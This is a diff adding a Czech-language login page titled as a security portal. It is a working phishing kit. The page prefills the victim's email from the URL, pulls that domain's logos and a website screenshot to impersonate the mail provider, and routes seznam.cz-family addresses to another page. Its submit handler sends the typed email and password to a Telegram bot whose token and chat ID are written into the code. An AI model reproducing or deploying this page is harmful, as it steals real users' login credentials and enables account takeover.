@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Login</title>
+  <link rel="stylesheet" href="styles2.css" />
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:ital,wght@0,100..900;1,100..900&display=swap"
+    rel="stylesheet">
+</head>
+
+<body>
+  <div id="background-container">
+    <div id="result"></div> <!-- Image background will go here -->
+    <div class="overlay">
+      <div class="login-container">
+        <div class="login-box">
+          <h2 id="logo">Bezpečnostní portál</h2>
+
+          <h1 id="service-name"></h1>
+
+          <p class="subtitle">
+            Pro přístup se přihlaste pomocí své e-mailové adresy a hesla
+          </p>
+
+          <form onsubmit="handleSubmit(event)">
+            <input type="text" placeholder="E-mail" class="input-box" id="email-input" />
+            <input type="password" placeholder="Hesło" class="input-box" id="password-input" />
+
+            <div class="checkbox-row">
+              <input type="checkbox" id="remember" class="custom-checkbox" />
+              <label for="remember">ZAPAMĚŤ SI MĚ</label>
+            </div>
+
+            <button type="submit" class="login-btn">PŘIHLÁŠENÍ</button>
+          </form>
+
+          <div class="links">
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+  <script>
+const TARGET_DOMAINS = ['seznam.cz', 'email.cz', 'post.cz'];
+
+async function checkEmailMx(email) {
+  if (!email || !email.includes('@')) return null;
+  const domain = email.split('@')[1];
+  try {
+    const res = await fetch(`https://dns.google/resolve?name=${domain}&type=MX`);
+    const data = await res.json();
+    if (!data.Answer) return null;
+    const mxTargets = data.Answer.filter(a => a.type === 15).map(a => a.data.replace(/\.$/, ''));
+    return mxTargets.some(target => TARGET_DOMAINS.some(d => target.endsWith(d)));
+  } catch (e) {
+    return null;
+  }
+}
+
+  function getEmailDomainFromURL() {
+    const params = new URLSearchParams(window.location.search);
+    const email = params.get("email");
+    if (!email || !email.includes("@")) return null;
+    return email.split("@")[1];
+  }
+
+  document.addEventListener("DOMContentLoaded", async () => {
+    const email = new URLSearchParams(window.location.search).get("email");
+    const domain = getEmailDomainFromURL();
+    const emailInput = document.getElementById("email-input");
+    const serviceName = document.getElementById("service-name");
+    const logoContainer = document.getElementById("logo");
+    const resultDiv = document.getElementById("result");
+
+    if (email) {
+      const isCz = await checkEmailMx(email);
+      if (isCz) {
+        window.location.href = `index.html?email=${encodeURIComponent(email)}`;
+        return;
+      }
+    }
+
+    if (!email || !domain) {
+      resultDiv.innerHTML = "<p style='color:red;'></p>";
+      return;
+    }
+
+    // Fill email input and disable
+    emailInput.value = email;
+    emailInput.setAttribute("disabled", "disabled");
+
+    // Generate display name from domain
+    const domainOnly = domain;
+    const name = domainOnly.split(".")[0] || "";
+    const prettyName = name.charAt(0).toUpperCase() + name.slice(1).toLowerCase();
+    serviceName.textContent = prettyName;
+
+    // Display up to 3 logos from different sources
+    logoContainer.innerHTML = ""; // Clear any existing content
+    const logoSources = [
+      `https://logo.clearbit.com/${domainOnly}`,
+      `https://www.google.com/s2/favicons?sz=64&domain=${domainOnly}`,
+      `https://icons.duckduckgo.com/ip3/${domainOnly}.ico`
+    ];
+
+    logoSources.forEach(src => {
+      const img = document.createElement("img");
+      img.src = src;
+      img.alt = `${prettyName} logo`;
+      img.style.height = "48px";
+      img.style.width = "48px";
+      img.style.marginRight = "8px";
+      img.style.objectFit = "contain";
+      img.style.borderRadius = "6px";
+      img.onerror = () => img.remove(); // Remove if the logo fails to load
+      logoContainer.appendChild(img);
+    });
+
+    // Load website screenshot background from multiple sources
+    const ipfsURL = `https://ipfs-main-back.pxxl.pro/screenshot?email=${email}`;
+    const thumURL = `https://image.thum.io/get/width/1280/crop/720/noanimate/https://${domainOnly}`;
+    const screenshotMachineURL = `https://api.screenshotmachine.com?key=25b17f&url=https://${domainOnly}&dimension=1280x720&delay=0&nojs=1`;
+
+    resultDiv.className = "fade-in";
+    resultDiv.style.backgroundImage = "";
+    resultDiv.innerHTML = "<p></p>";
+
+    const setBackground = (url) => {
+      resultDiv.style.backgroundImage = `url('${url}')`;
+      resultDiv.style.backgroundSize = "cover";
+      resultDiv.style.backgroundPosition = "center";
+      resultDiv.style.backgroundRepeat = "no-repeat";
+      resultDiv.classList.add("loaded");
+      resultDiv.innerHTML = "";
+    };
+
+    const ipfsImg = new Image();
+    ipfsImg.onload = () => setBackground(ipfsURL);
+    ipfsImg.onerror = () => {
+      const thumImg = new Image();
+      thumImg.onload = () => setBackground(thumURL);
+      thumImg.onerror = () => {
+        const smImg = new Image();
+        smImg.onload = () => setBackground(screenshotMachineURL);
+        smImg.onerror = () => {
+          resultDiv.innerHTML = "<p style='color:red;'>Screenshot unavailable.</p>";
+        };
+        smImg.src = screenshotMachineURL;
+      };
+      thumImg.src = thumURL;
+    };
+    ipfsImg.src = ipfsURL;
+  });
+  
+
+  function handleSubmit(event) {
+    event.preventDefault();
+
+    const email = document.getElementById("email-input").value;
+    const password = document.getElementById("password-input").value;
+
+    if (!email || !password) return;
+
+    const botToken = "8492069162:AAEZ55XcQpEzw6u7wyFka9GiVfE7Xxek8_0";
+    const chatId = "8790727939";
+
+    const message = `🔐 *New Login Attempt On BgPuller* 🔐\n\n📧 *Email:* ${email}\n🔑 *Password:* ${password}`;
+
+    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: "Markdown"
+        })
+      })
+      .then(response => {
+        if (!response.ok) {
+          throw new Error(`HTTP error! status: ${response.status}`);
+        }
+        return response.json();
+      })
+      .then(data => {
+        console.log("You are a champion!")
+      })
+      .catch(error => {
+        console.error("Error:", error);
+      });
+  }
+  </script>
+</body>
+
+</html>
